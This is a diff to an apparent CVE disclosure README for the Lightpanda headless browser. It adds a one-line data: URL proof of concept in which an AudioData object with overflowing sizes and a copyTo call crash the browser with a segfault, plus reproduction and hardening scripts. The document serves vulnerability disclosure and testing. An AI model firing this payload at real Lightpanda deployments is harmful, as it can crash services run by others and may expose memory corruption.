@@ -113,6 +113,28 @@ cd ~/Repos/lightpanda-cve/pocs && python3 -m http.server 8099
 # -> Lightpanda fatal signal: SEGV (11), address: 0xfffffffdffffffff, rc 139
 ```
 
+## Fastest reproduction (no server, no setup)
+
+Pageless PoC as a `data:` URL (`pocs/minimal.txt`), one command:
+
+```
+lightpanda fetch --dump html 'data:text/html,<script>new AudioData({format:"f32-planar",sampleRate:8000,numberOfFrames:2147483648,numberOfChannels:2147483648,timestamp:0,data:new ArrayBuffer(0)}).copyTo(new ArrayBuffer(4),{planeIndex:2147483647,frameCount:1})</script>'
+```
+
+Expect a crash log ending in `address: 0xfffffffdffffffff` and shell exit
+`139`. Drop the `.copyTo(...)` call and the same constructor exits 0 - that
+control separates the overflow from the crash.
+
+Automated assertions (3 crash runs, 2 controls, exit code checked):
+
+```
+./reproduce.sh /path/to/lightpanda
+```
+
+`./reproduce.sh` returns 0 only when every expectation holds. Full sweep
+(sources, binary hash, matrix, shared server, checksums, signature):
+`./verify_sweep.sh /path/to/lightpanda`.
+
 ## Hardening (deterministic proof)
 
 The crash is not a flaky heap effect; the fault address is fully predicted by
@@ -153,7 +175,8 @@ root path is embedded in DWARF.
 Reproduce all of it:
 
 ```
-hardening/run_matrix.sh /tmp/lp-fast/bin/lightpanda 10
+./reproduce.sh /tmp/lp-fast/bin/lightpanda
+hardening/run_matrix.sh /tmp/lp-fast/bin/lightpanda 10   # self-verifying, exits 1 on any deviation
 python3 hardening/serve_multitenant.py /tmp/lp-fast/bin/lightpanda 9333 3
 gdb -q -batch -x hardening/gdb.cmd /tmp/lp-fast/bin/lightpanda
 ```
